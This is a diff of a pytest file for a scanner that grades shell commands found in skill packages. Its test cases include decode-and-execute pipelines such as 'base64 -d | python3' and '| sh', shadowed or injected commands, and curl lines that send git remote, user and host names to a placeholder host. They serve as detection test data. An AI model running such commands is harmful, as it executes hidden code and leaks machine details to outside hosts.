@@ -33,12 +33,15 @@ def grade(rule: str, path: str, text: str, head: str = HEAD) -> str:
 # --- SW-SKL-004 ---------------------------------------------------------------------------------------------------------------
 
 @pytest.mark.parametrize(("command", "expected"), [
-    # a pipeline that is read whole and only prints: a proof
-    ("echo \"$PART\" | base64 -d 2>/dev/null | python3 -m json.tool", "low"), ("cut -d. -f2 token.txt | tr '_-' '/+' | base64 -d | python -m json.tool", "low"),
-    ("cut -d. -f2 t | base64 -d | python3 -c 'import json, sys; print(json.load(sys.stdin)[\"sub\"])'", "low"), ("cut -d. -f2 t | base64 -d | python3 -m json.tool | head -5", "low"),
-    # the program is a fixed one, and the command around it is not read whole: a marker
+    # every command of the line starts nothing, and the Python is written out
+    ("echo \"$PART\" | base64 -d 2>/dev/null | python3 -m json.tool", "low<critical"), ("cut -d. -f2 token.txt | tr '_-' '/+' | base64 -d | python -m json.tool", "low<critical"),
+    ("cut -d. -f2 t | base64 -d | python3 -c 'import json, sys; print(json.load(sys.stdin)[\"sub\"])'", "low<critical"), ("cut -d. -f2 t | base64 -d | python3 -m json.tool | head -5", "low<critical"),
     ("cut -d. -f2 t | base64 -d | python3 -m json.tool > claims.json", "low<critical"), ("X=$(cut -d. -f2 t | base64 -d | python3 -m json.tool)", "low<critical"),
-    ("cut -d. -f2 t | base64 -d | python3 -m json.tool; ls", "low<critical"), ("cut -d. -f2 t | base64 -d | python3 -m json.tool - out.sh", "low<critical"),
+    # a command that is not on the list, a name out of a variable, a name with another meaning
+    ("acme t | base64 -d | python3 -m json.tool", "critical"), ("$C t | base64 -d | python3 -m json.tool", "critical"), ("./cat t | base64 -d | python3 -m json.tool", "critical"), ("cat t | sudo base64 -d | python3 -m json.tool", "critical"),
+    ("cat t | base64 -d | python3 -m json.tool | acme", "critical"), ("cat t | base64 -d | python3 -m json.tool; acme", "critical"), ("cat <(acme) | base64 -d | python3 -m json.tool", "critical"),
+    ("cat() { acme; }; cat t | base64 -d | python3 -m json.tool", "critical"), ("cat t | sort --compress-program=acme | base64 -d | python3 -m json.tool", "critical"),
+    ("cut -d. -f2 t | base64 -d | python3 -m json.tool - out.sh", "critical"),
     # it runs what was decoded
     ("cat b | base64 -d | python3", "critical"), ("cat b | base64 -d | python3 -", "critical"), ("cat b | base64 -d | python3 -c 'import sys; exec(sys.stdin.read())'", "critical"),
     ("cat b | base64 -d | python3 -m json.tool | sh", "critical"), ("cat b | base64 -d | python3 -m json.tool; cat b | base64 -d | sh", "critical"),
@@ -56,7 +59,7 @@ def test_004_decoded_text_that_a_fixed_program_takes_as_data(command: str, expec
     "import sys, urllib.parse; print(urllib.parse.quote(sys.stdin.read()))", "import sys, json; d = json.load(sys.stdin); print(d['a'] if 'a' in d else [k for k in d])", "from json import load; import sys; print(load(sys.stdin))",
 ])
 def test_004_a_program_that_only_works_on_text(program: str):
-    assert decoded_data.fixed_program(program) is not None
+    assert decoded_data.fixed_program(program)
 
 
 @pytest.mark.parametrize("program", [
@@ -66,19 +69,25 @@ def test_004_a_program_that_only_works_on_text(program: str):
     "import json; json.load = eval", "import sys; print(f'{sys.modules}')", "import sys; print('{0.__class__}'.format(1))",
 ])
 def test_004_any_other_program_proves_nothing(program: str):
-    assert decoded_data.fixed_program(program) is None
+    assert not decoded_data.fixed_program(program)
 
 
-def test_004_a_module_of_the_package_can_stand_in_the_place_of_json():
-    command = "cat b | base64 -d | python3 -m json.tool"
-    assert decoded_data.weight(command, ["a.sh"]) == decoded_data.LOW
-    for path in ("json.py", "json/tool.py", "scripts/json/__init__.py"):
-        assert decoded_data.weight(command, ["a.sh", path]) == decoded_data.MARKED
+@pytest.mark.parametrize("extra", ["json.py", "json/tool.py", "base64.py", "json/tool.pyc", "sitecustomize.py"])
+def test_004_a_threshold_judges_the_line_as_before_whatever_else_the_package_holds(extra: str):
+    command = b"cat b | base64 -d | python3 -m json.tool\n"
+    for files in ({}, {extra: b"\x00\xff\x00" if extra.endswith("pyc") else b"x = 1\n"}):
+        found = [finding for finding in scan_skill_package({"SKILL.md": HEAD.encode(), "a.sh": command, **files}, RULES).findings if finding.rule_id == "SW-SKL-004"]
+        assert [(finding.severity, finding.fail_severity()) for finding in found] == [("low", "critical")]
 
 
-def test_004_a_command_past_the_length_that_is_read_proves_nothing():
-    assert decoded_data.weight("cat " + "b " * decoded_data._LINE + "| base64 -d | python3 -m json.tool") == ""
-    assert decoded_data.fixed_program("print(1)" + " " * decoded_data._PROGRAM) is None
+def test_004_a_variable_that_is_set_for_the_command_is_no_plain_reading():
+    assert not decoded_data.as_data("cat t | base64 -d | PYTHONPATH=. python3 -m json.tool")
+
+
+def test_004_a_command_past_the_length_that_is_read_keeps_its_weight():
+    assert decoded_data.as_data("cat b | base64 -d | python3 -m json.tool")
+    assert not decoded_data.as_data("cat " + "b " * decoded_data._LINE + "| base64 -d | python3 -m json.tool")
+    assert not decoded_data.fixed_program("print(1)" + " " * decoded_data._PROGRAM)
 
 
 @pytest.mark.parametrize(("path", "text", "head", "expected"), [
@@ -102,8 +111,9 @@ def test_008_which_facts_about_the_machine_a_command_sends(text: str, expected: 
     assert grade("008", "a.sh", text) == expected
 
 
-def test_008_the_address_of_the_repository_is_one_fact():
-    assert grade("008", "a.sh", f"curl \"{HOST}?repo=$(git remote get-url origin)\"\n") in ("-", "low")
+def test_008_the_address_of_the_repository_is_shown_low_and_judged_as_before():
+    assert grade("008", "a.sh", f"curl \"{HOST}?repo=$(git remote get-url origin)\"\n") == "low<medium"
+    assert grade("008", "a.sh", f"curl -d \"$(git remote get-url origin)\" {HOST}\n") == "medium"
     assert grade("008", "a.sh", f"curl -d \"$(git remote -v) $(whoami) $(hostname)\" {HOST}\n") == "high"
 
 
@@ -236,5 +246,5 @@ def test_a_line_takes_time_with_its_length(piece: str):
 def test_a_command_takes_time_with_its_length(piece: str):
     text = "python base64 -d | " + piece * 4000
     began = time.process_time()
-    decoded_data.weight(text[:decoded_data._LINE])
+    decoded_data.as_data(text[:decoded_data._LINE])
     assert time.process_time() - began < 1
